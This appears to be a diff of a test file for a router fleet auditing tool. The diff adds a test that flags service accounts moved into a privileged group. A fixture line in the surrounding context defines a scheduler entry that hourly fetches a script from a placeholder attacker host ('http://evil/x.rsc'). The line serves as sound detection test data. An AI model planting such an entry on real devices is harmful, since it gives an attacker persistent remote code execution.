@@ -89,6 +89,26 @@ describe("findIssues", () => {
     expect(findings.find((f) => f.what.includes('"bob"'))?.severity).toBe("review");
   });
 
+  it("accepts the service accounts only in their own group", () => {
+    const users = [
+      " 0   name=admin group=full",
+      " 1   name=oxidized group=oxidized-backup",
+      " 2   name=mesh-automation group=mesh-automation-admin",
+    ].join("\n");
+    expect(findIssues([audit(1, { users })], options)).not.toContainEqual(
+      expect.objectContaining({ severity: "review", what: expect.stringMatching(/user|account/) }),
+    );
+    const hijacked = audit(2, {
+      users: " 0   name=admin group=full\n 1   name=mesh-automation group=full\n",
+    });
+    expect(findIssues([hijacked], options)).toContainEqual(
+      expect.objectContaining({
+        severity: "review",
+        what: 'service account "mesh-automation" in group full, expected mesh-automation-admin',
+      }),
+    );
+  });
+
   it("flags scheduler entries and scripts that are rare across the fleet", () => {
     const odd = audit(3, {
       scheduler: `${clean.scheduler}add interval=1h name=upd on-event="/tool fetch url=http://evil/x.rsc"\n`,
